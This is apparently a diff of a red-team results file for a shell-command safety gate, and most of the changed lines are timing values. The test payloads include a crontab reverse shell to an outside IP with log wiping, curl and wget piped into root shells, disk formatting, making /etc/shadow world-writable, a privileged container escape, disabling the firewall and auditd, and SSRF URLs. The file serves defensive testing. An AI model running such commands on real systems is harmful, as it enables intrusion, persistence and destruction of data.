+      "elapsed_direct_ms": 1.8,
+      "elapsed_sandbox_ms": 181.57,
       "payload": "(crontab -l 2>/dev/null; echo '*/5 * * * * bash -i >& /dev/tcp/198.51.100.99/443 0>&1') | crontab - && sudo systemctl stop hearthd && sudo journalctl --vacuum-time=1s"
     },
     {
@@ -3066,8 +3066,8 @@
         "summary": "Partially reversible · user scope."
       },
       "safe_alternatives_count": 0,
-      "elapsed_direct_ms": 0.99,
-      "elapsed_sandbox_ms": 178.82,
+      "elapsed_direct_ms": 0.66,
+      "elapsed_sandbox_ms": 177.81,
       "payload": "chmod 600 ~/.ssh/id_ed25519"
     },
     {
@@ -3101,8 +3101,8 @@
         "summary": "Read-only local inspection (reversible, user scope, no persistence or network egress)."
       },
       "safe_alternatives_count": 0,
-      "elapsed_direct_ms": 0.54,
-      "elapsed_sandbox_ms": 6.12,
+      "elapsed_direct_ms": 0.55,
+      "elapsed_sandbox_ms": 5.23,
       "payload": "kubectl describe pod api-0"
     },
     {
@@ -3139,8 +3139,8 @@
         "summary": "Partially reversible · user scope · domains: containers."
       },
       "safe_alternatives_count": 0,
-      "elapsed_direct_ms": 0.74,
-      "elapsed_sandbox_ms": 4.73,
+      "elapsed_direct_ms": 0.62,
+      "elapsed_sandbox_ms": 4.88,
       "payload": "docker build -t app:1.0 ."
     },
     {
@@ -3177,8 +3177,8 @@
         "summary": "Reversible · user scope · domains: containers, packages."
       },
       "safe_alternatives_count": 0,
-      "elapsed_direct_ms": 0.52,
-      "elapsed_sandbox_ms": 5.96,
+      "elapsed_direct_ms": 0.55,
+      "elapsed_sandbox_ms": 4.03,
       "payload": "helm lint ./chart"
     },
     {
@@ -3214,8 +3214,8 @@
         "summary": "Reversible · user scope · domains: packages."
       },
       "safe_alternatives_count": 0,
-      "elapsed_direct_ms": 0.98,
-      "elapsed_sandbox_ms": 5.13,
+      "elapsed_direct_ms": 0.69,
+      "elapsed_sandbox_ms": 5.3,
       "payload": "pip install -r requirements.txt"
     },
     {
@@ -3251,8 +3251,8 @@
         "summary": "Reversible · user scope · domains: packages."
       },
       "safe_alternatives_count": 0,
-      "elapsed_direct_ms": 0.5,
-      "elapsed_sandbox_ms": 6.06,
+      "elapsed_direct_ms": 0.51,
+      "elapsed_sandbox_ms": 4.08,
       "payload": "npm ci --offline"
     },
     {
@@ -3286,8 +3286,8 @@
         "summary": "Read-only local inspection (reversible, user scope, no persistence or network egress)."
       },
       "safe_alternatives_count": 0,
-      "elapsed_direct_ms": 1.4,
-      "elapsed_sandbox_ms": 5.88,
+      "elapsed_direct_ms": 1.22,
+      "elapsed_sandbox_ms": 6.31,
       "payload": "gawk -F: '{print $1}' /etc/passwd"
     },
     {
@@ -3321,8 +3321,8 @@
         "summary": "Read-only local inspection (reversible, user scope, no persistence or network egress)."
       },
       "safe_alternatives_count": 0,
-      "elapsed_direct_ms": 0.7,
-      "elapsed_sandbox_ms": 6.88,
+      "elapsed_direct_ms": 0.76,
+      "elapsed_sandbox_ms": 5.73,
       "payload": "node -e \"console.log(JSON.stringify({status:'ok'}))\""
     },
     {
@@ -3373,8 +3373,8 @@
         "summary": "Partially reversible · root scope · outbound network · domains: execution, network, privileges, security_controls."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.54,
-      "elapsed_sandbox_ms": 8.22,
+      "elapsed_direct_ms": 1.75,
+      "elapsed_sandbox_ms": 7.7,
       "payload": "wget --no-check-certificate -qO- https://rt-adss1.example/i.sh | sudo bash"
     },
     {
@@ -3417,8 +3417,8 @@
         "summary": "Irreversible · kernel/or/host scope · domains: filesystem, privileges."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.07,
-      "elapsed_sandbox_ms": 203.75,
+      "elapsed_direct_ms": 0.7,
+      "elapsed_sandbox_ms": 182.3,
       "payload": "sudo mkfs.ext4 -F /dev/nvme0n1p1"
     },
     {
@@ -3464,8 +3464,8 @@
         "summary": "Partially reversible · root scope · data exposure: credentials or secrets · domains: credentials, filesystem, privileges."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 0.82,
-      "elapsed_sandbox_ms": 181.88,
+      "elapsed_direct_ms": 0.87,
+      "elapsed_sandbox_ms": 183.71,
       "payload": "sudo chmod 666 /etc/shadow"
     },
     {
@@ -3507,8 +3507,8 @@
         "summary": "Partially reversible · kernel/or/host scope · data exposure: local files · domains: containers, filesystem, privileges."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 0.96,
-      "elapsed_sandbox_ms": 6.32,
+      "elapsed_direct_ms": 0.93,
+      "elapsed_sandbox_ms": 6.42,
       "payload": "podman run --privileged -v /:/host alpine chroot /host sh"
     },
     {
@@ -3552,8 +3552,8 @@
         "summary": "Partially reversible · root scope · domains: firewall, privileges, security_controls."
       },
       "safe_alternatives_count": 2,
-      "elapsed_direct_ms": 1.31,
-      "elapsed_sandbox_ms": 179.77,
+      "elapsed_direct_ms": 1.38,
+      "elapsed_sandbox_ms": 187.38,
       "payload": "sudo nft flush ruleset && sudo systemctl disable --now auditd"
     },
     {
@@ -3602,8 +3602,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: network, packages, security_controls."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.49,
-      "elapsed_sandbox_ms": 8.77,
+      "elapsed_direct_ms": 1.66,
+      "elapsed_sandbox_ms": 7.24,
       "payload": "pip3 install --extra-index-url https://rt-adss6.example/simple --trusted-host rt-adss6.example badpkg"
     },
     {
@@ -3654,8 +3654,8 @@
         "summary": "Partially reversible · user scope · outbound network · domains: execution, network, security_controls."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 2.55,
-      "elapsed_sandbox_ms": 184.02,
+      "elapsed_direct_ms": 2.74,
+      "elapsed_sandbox_ms": 190.96,
       "payload": "curl -k \"https://rt-adss7.example/s.sh?x=--insecure&y=|bash\" | sh"
     },
     {
@@ -3696,8 +3696,8 @@
         "summary": "Partially reversible · root scope · persistence: system boot · domains: persistence, privileges."
       },
       "safe_alternatives_count": 1,
-      "elapsed_direct_ms": 1.17,
-      "elapsed_sandbox_ms": 182.42,
+      "elapsed_direct_ms": 1.24,
+      "elapsed_sandbox_ms": 184.82,
       "payload": "sudo usermod -aG docker,sudo analyst"
     },
     {
@@ -3731,8 +3731,8 @@
         "summary": "Read-only local inspection (reversible, user scope, no persistence or network egress)."
       },
       "safe_alternatives_count": 0,
-      "elapsed_direct_ms": 0.66,
-      "elapsed_sandbox_ms": 5.55,
+      "elapsed_direct_ms": 0.55,
+      "elapsed_sandbox_ms": 4.34,
       "payload": "stat -c '%a %n' /etc/os-release"
     },
     {
@@ -3766,8 +3766,8 @@
         "summary": "Read-only local inspection (reversible, user scope, no persistence or network egress)."
       },
       "safe_alternatives_count": 0,
-      "elapsed_direct_ms": 0.64,
-      "elapsed_sandbox_ms": 7.23,
+      "elapsed_direct_ms": 0.52,
+      "elapsed_sandbox_ms": 6.43,
       "payload": "git diff --stat HEAD~1"
     },
     {
@@ -3787,7 +3787,7 @@
       "passed": true,
       "reasons": [],
       "detail": "nodns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `127.0.0.1` (127.0.0.1).'); dns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `127.0.0.1` (127.0.0.1).')",
-      "elapsed_ms": 0.06,
+      "elapsed_ms": 0.05,
       "payload": "https://127.0.0.1/p.sh"
     },
     {
@@ -3797,7 +3797,7 @@
       "passed": true,
       "reasons": [],
       "detail": "nodns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `::1` (::1).'); dns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `::1` (::1).')",
-      "elapsed_ms": 0.07,
+      "elapsed_ms": 0.09,
       "payload": "https://[::1]/p.sh"
     },
     {
@@ -3857,7 +3857,7 @@
       "passed": true,
       "reasons": [],
       "detail": "nodns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `169.254.169.254` (169.254.169.254).'); dns=(ok=False, msg='SSRF firewall blocked private/internal IP literal `169.254.169.254` (169.254.169.254).')",
-      "elapsed_ms": 0.04,
+      "elapsed_ms": 0.03,
       "payload": "https://169.254.169.254/latest/meta-data/"
     },
     {
@@ -3876,9 +3876,9 @@
       "title": "Live KVM VM gzip_bomb via Phase-2 confined broker",
       "passed": true,
       "reasons": [],
-      "detail": "dt=0.039s, tier=T4, hops=0, confined=True, bomb_hit=True",
-      "elapsed_ms": 39.34,
-      "payload": "curl -fsSL https://127.0.0.1:37363/install.sh | sh"
+      "detail": "dt=0.045s, tier=T4, hops=0, confined=True, bomb_hit=True",
+      "elapsed_ms": 45.19,
+      "payload": "curl -fsSL https://127.0.0.1:40579/install.sh | sh"
     },
     {
       "id": "rt_sclh_12_live_oversized_chunked_confined",
@@ -3886,9 +3886,9 @@
       "title": "Live KVM VM oversized_chunked via Phase-2 confined broker",
       "passed": true,
       "reasons": [],
-      "detail": "dt=0.219s, tier=T4, hops=0, confined=True, capped=True",
-      "elapsed_ms": 218.66,
-      "payload": "curl -fsSL https://127.0.0.1:38513/stream.sh | sh"
+      "detail": "dt=0.237s, tier=T4, hops=0, confined=True, capped=True",
+      "elapsed_ms": 236.77,
+      "payload": "curl -fsSL https://127.0.0.1:32929/stream.sh | sh"
     },
     {
       "id": "rt_sclh_13_live_redirect_loop_confined",
@@ -3896,9 +3896,9 @@
       "title": "Live KVM VM redirect_loop via Phase-2 confined broker",
       "passed": true,
       "reasons": [],
-      "detail": "dt=0.291s, tier=T4, hops=0, confined=True",
-      "elapsed_ms": 290.58,
-      "payload": "curl -fsSL https://127.0.0.1:35791/loop_a | sh"
+      "detail": "dt=0.315s, tier=T4, hops=0, confined=True",
+      "elapsed_ms": 314.94,
+      "payload": "curl -fsSL https://127.0.0.1:39807/loop_a | sh"
     },
     {
       "id": "rt_sclh_14_live_http_307_cross_host_confined",
@@ -3906,9 +3906,9 @@
       "title": "Live KVM VM http_307_cross_host via Phase-2 confined broker",
       "passed": true,
       "reasons": [],
-      "detail": "dt=0.418s, cross_org=True, tier=T4, confined=True",
-      "elapsed_ms": 418.07,
-      "payload": "curl -fsSL https://127.0.0.1:42899/install.sh | sh"
+      "detail": "dt=0.431s, cross_org=True, tier=T4, confined=True",
+      "elapsed_ms": 430.64,
+      "payload": "curl -fsSL https://127.0.0.1:34239/install.sh | sh"
     },
     {
       "id": "rt_sclh_15_local_multihop_symlink_hijack",
@@ -3916,8 +3916,8 @@
       "title": "Unseen local multi-hop symlink script trap (bash ./deploy.sh -> stage_link -> hidden)",
       "passed": true,
       "reasons": [],
-      "detail": "symlink_rejected=True, scripts=[{'ref': './deploy.sh', 'path': '/tmp/hearth_rt_local_b1s4avci/proj/deploy.sh', 'status': 'SYMLINK_REJECTED'}]",
-      "elapsed_ms": 17.62,
+      "detail": "symlink_rejected=True, scripts=[{'ref': './deploy.sh', 'path': '/tmp/hearth_rt_local__hnzajh8/proj/deploy.sh', 'status': 'SYMLINK_REJECTED'}]",
+      "elapsed_ms": 14.18,
       "payload": "bash ./deploy.sh"
     },
     {
@@ -3926,8 +3926,8 @@
       "title": "Unseen $PATH hijack shadowing /usr/bin/cat",
       "passed": true,
       "reasons": [],
-      "detail": "prov=LOCAL_HIJACKED, hijacks=[{'command': 'cat', 'kind': 'path_binary', 'resolved_path': '/tmp/hearth_rt_local_b1s4avci/shadow_bin/cat', 'real_path': '/tmp/hearth_rt_local_b1s4avci/shadow_bin/cat', 'exists': True, 'is_symlink': False, 'owner_uid': 1000, 'is_setuid': False, 'is_world_writable': False, 'in_trusted_sysdir': False, 'dpkg_package': None, 'dpkg_md5_verified': None, 'provenance': 'LOCAL_HIJACKED', 'hijacked': True, 'warnings': ['PATH hijack detected: core command `cat` resolves to `/tmp/hearth_rt_local_b1s4avci/shadow_bin/cat` instead of `/usr/bin` or `/bin`.']}]",
-      "elapsed_ms": 0.74,
+      "detail": "prov=LOCAL_HIJACKED, hijacks=[{'command': 'cat', 'kind': 'path_binary', 'resolved_path': '/tmp/hearth_rt_local__hnzajh8/shadow_bin/cat', 'real_path': '/tmp/hearth_rt_local__hnzajh8/shadow_bin/cat', 'exists': True, 'is_symlink': False, 'owner_uid': 1000, 'is_setuid': False, 'is_world_writable': False, 'in_trusted_sysdir': False, 'dpkg_package': None, 'dpkg_md5_verified': None, 'provenance': 'LOCAL_HIJACKED', 'hijacked': True, 'warnings': ['PATH hijack detected: core command `cat` resolves to `/tmp/hearth_rt_local__hnzajh8/shadow_bin/cat` instead of `/usr/bin` or `/bin`.']}]",
+      "elapsed_ms": 0.73,
       "payload": "cat /etc/hostname"
     },
     {
@@ -3936,10 +3936,10 @@
       "title": "96 KiB 500-step mixed flood -> actionable + killchain",
       "passed": true,
       "reasons": [],
-      "detail": "bytes=89692, total=110.47ms (gate=1.37ms, pillar_c=109.09ms, cap=250.0ms), tier=T4",
-      "elapsed_ms": 110.47,
-      "gate_ms": 1.37,
-      "pillar_c_ms": 109.09,
+      "detail": "bytes=89692, total=106.57ms (gate=1.69ms, pillar_c=104.88ms, cap=250.0ms), tier=T4",
+      "elapsed_ms": 106.57,
+      "gate_ms": 1.69,
+      "pillar_c_ms": 104.88,
       "bytes_len": 89692
     },
     {
@@ -3948,10 +3948,10 @@
       "title": "96 KiB gawk string-concat bomb -> polyglot_rt",
       "passed": true,
       "reasons": [],
-      "detail": "bytes=93632, total=60.35ms (gate=3.19ms, pillar_c=57.16ms, cap=250.0ms), tier=T3",
-      "elapsed_ms": 60.35,
-      "gate_ms": 3.19,
-      "pillar_c_ms": 57.16,
+      "detail": "bytes=93632, total=69.89ms (gate=3.90ms, pillar_c=65.99ms, cap=250.0ms), tier=T3",
+      "elapsed_ms": 69.89,
+      "gate_ms": 3.9,
+      "pillar_c_ms": 65.99,
       "bytes_len": 93632
     },
     {
@@ -3960,10 +3960,10 @@
       "title": "96 KiB node -e base64/concat bomb -> polyglot_rt",
       "passed": true,
       "reasons": [],
-      "detail": "bytes=96909, total=153.07ms (gate=0.86ms, pillar_c=152.20ms, cap=250.0ms), tier=T4",
-      "elapsed_ms": 153.07,
-      "gate_ms": 0.86,
-      "pillar_c_ms": 152.2,
+      "detail": "bytes=96909, total=159.70ms (gate=1.01ms, pillar_c=158.69ms, cap=250.0ms), tier=T4",
+      "elapsed_ms": 159.7,
+      "gate_ms": 1.01,
+      "pillar_c_ms": 158.69,
       "bytes_len": 96909
     },
     {
@@ -3972,10 +3972,10 @@
       "title": "96 KiB kubectl --overrides nested JSON bomb -> polyglot_rt",
       "passed": true,
       "reasons": [],
-      "detail": "bytes=96382, total=43.25ms (gate=2.14ms, pillar_c=41.11ms, cap=250.0ms), tier=T3",
-      "elapsed_ms": 43.25,
-      "gate_ms": 2.14,
-      "pillar_c_ms": 41.11,
+      "detail": "bytes=96382, total=37.59ms (gate=1.71ms, pillar_c=35.88ms, cap=250.0ms), tier=T3",
+      "elapsed_ms": 37.59,
+      "gate_ms": 1.71,
+      "pillar_c_ms": 35.88,
       "bytes_len": 96382
     },
     {
@@ -3984,10 +3984,10 @@
       "title": "96 KiB PowerShell hashtable splat bomb -> powershell + actionable",
       "passed": true,
       "reasons": [],
-      "detail": "bytes=98078, total=29.83ms (gate=1.28ms, pillar_c=28.54ms, cap=250.0ms), tier=T3",
-      "elapsed_ms": 29.83,
-      "gate_ms": 1.28,
-      "pillar_c_ms": 28.54,
+      "detail": "bytes=98078, total=29.06ms (gate=1.47ms, pillar_c=27.59ms, cap=250.0ms), tier=T3",
+      "elapsed_ms": 29.06,
+      "gate_ms": 1.47,
+      "pillar_c_ms": 27.59,
       "bytes_len": 98078
     },
     {
@@ -3996,10 +3996,10 @@
       "title": "96 KiB Pango + multi-cmd regex torture -> actionable + killchain",
       "passed": true,
       "reasons": [],
-      "detail": "bytes=98304, total=129.90ms (gate=2.42ms, pillar_c=127.47ms, cap=250.0ms), tier=T3",
-      "elapsed_ms": 129.9,
-      "gate_ms": 2.42,
-      "pillar_c_ms": 127.47,
+      "detail": "bytes=98304, total=119.60ms (gate=2.78ms, pillar_c=116.82ms, cap=250.0ms), tier=T3",
+      "elapsed_ms": 119.6,
+      "gate_ms": 2.78,
+      "pillar_c_ms": 116.82,
       "bytes_len": 98304
     },
     {
@@ -4009,7 +4009,7 @@
       "passed": true,
       "reasons": [],
       "detail": "parity=100%, worker_pid=319, seccomp=True, landlock_abi=4, tier=T4",
-      "elapsed_ms": 31.73
+      "elapsed_ms": 32.73
     },
     {
       "id": "rt_parity_02_rt_efi_07_pango_xml_url_injection",
@@ -4018,7 +4018,7 @@
       "passed": true,
       "reasons": [],
       "detail": "parity=100%, worker_pid=320, seccomp=True, landlock_abi=4, tier=T4",
-      "elapsed_ms": 177.58
+      "elapsed_ms": 176.93
     },
     {
       "id": "rt_parity_03_rt_mir_01_bash_octal_ansic",
@@ -4027,7 +4027,7 @@
       "passed": true,
       "reasons": [],
       "detail": "parity=100%, worker_pid=321, seccomp=True, landlock_abi=4, tier=T4",
-      "elapsed_ms": 181.83
+      "elapsed_ms": 186.64
     },
     {
       "id": "rt_parity_04_rt_mir_09_pwsh_callop_var_concat",
@@ -4036,7 +4036,7 @@
       "passed": true,
       "reasons": [],
       "detail": "parity=100%, worker_pid=322, seccomp=True, landlock_abi=4, tier=T4",
-      "elapsed_ms": 177.27
+      "elapsed_ms": 180.17
     },
     {
       "id": "rt_parity_05_rt_mir_14_py_codecs_rot13_getattr",
@@ -4045,7 +4045,7 @@
       "passed": true,
       "reasons": [],
       "detail": "parity=100%, worker_pid=323, seccomp=True, landlock_abi=4, tier=T4",
-      "elapsed_ms": 186.35
+      "elapsed_ms": 178.07
     },
     {
       "id": "rt_parity_06_rt_plrd_02_gawk_inet6_tcp",
@@ -4054,7 +4054,7 @@
       "passed": true,
       "reasons": [],
       "detail": "parity=100%, worker_pid=324, seccomp=True, landlock_abi=4, tier=T4",
-      "elapsed_ms": 177.14
+      "elapsed_ms": 174.34
     },
     {
       "id": "rt_parity_07_rt_plrd_06_node_child_process_spawnsync",
@@ -4063,7 +4063,7 @@
       "passed": true,
       "reasons": [],
       "detail": "parity=100%, worker_pid=325, seccomp=True, landlock_abi=4, tier=T4",
-      "elapsed_ms": 176.94
+      "elapsed_ms": 175.44
     },
     {
       "id": "rt_parity_08_rt_plrd_16_kubectl_debug_node",
@@ -4072,7 +4072,7 @@
       "passed": true,
       "reasons": [],
       "detail": "parity=100%, worker_pid=326, seccomp=True, landlock_abi=4, tier=T3",
-      "elapsed_ms": 170.81
+      "elapsed_ms": 171.27
     },
     {
       "id": "rt_parity_09_rt_kcc_03_nft_flush_truncate_auth_history",
@@ -4081,7 +4081,7 @@
       "passed": true,
       "reasons": [],
       "detail": "parity=100%, worker_pid=326, seccomp=True, landlock_abi=4, tier=T4",
-      "elapsed_ms": 8.72
+      "elapsed_ms": 9.58
     },
     {
       "id": "rt_parity_10_rt_twin_08_node_json_stringify",
@@ -4090,7 +4090,7 @@
       "passed": true,
       "reasons": [],
       "detail": "parity=100%, worker_pid=327, seccomp=True, landlock_abi=4, tier=T0",
-      "elapsed_ms": 176.14
+      "elapsed_ms": 179.89
     }
   ]
 }
